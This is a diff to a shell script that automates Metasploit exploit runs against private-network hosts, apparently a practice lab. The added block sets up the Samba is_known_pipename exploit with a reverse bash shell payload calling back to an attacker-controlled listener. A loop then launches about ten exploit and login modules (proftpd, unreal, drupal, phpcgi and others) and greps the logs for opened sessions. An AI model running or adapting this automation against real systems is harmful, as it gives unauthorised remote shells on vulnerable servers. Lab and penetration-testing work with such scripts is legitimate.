@@ -144,9 +144,23 @@ sessions -l
 exit -y
 RC
 
-for m in proftpd unreal continuum drupal ssh_login phpmyadmin drupageddon phpcgi samba drb; do
+
+mkrc samba_pipename <<'RC'
+setg RHOSTS 192.168.56.20
+setg LHOST 192.168.56.10
+setg LPORT 4453
+use exploit/linux/samba/is_known_pipename
+set RPORT 445
+set PAYLOAD cmd/unix/reverse_bash
+run
+sleep 30
+sessions -l
+exit -y
+RC
+
+for m in proftpd unreal ssh_login samba_pipename continuum drupal phpmyadmin phpcgi drb; do
   echo "=== 2.$m start ==="
-  timeout 140 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
+  timeout 120 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
   echo "msf_rc=$? ($m)"
   grep -E "session [0-9]+ opened|Exploit completed|Exploit failed|no session|Auxiliary module|Login Successful|Login Failed|Success: " "$D/$m.log" | tail -3
   echo
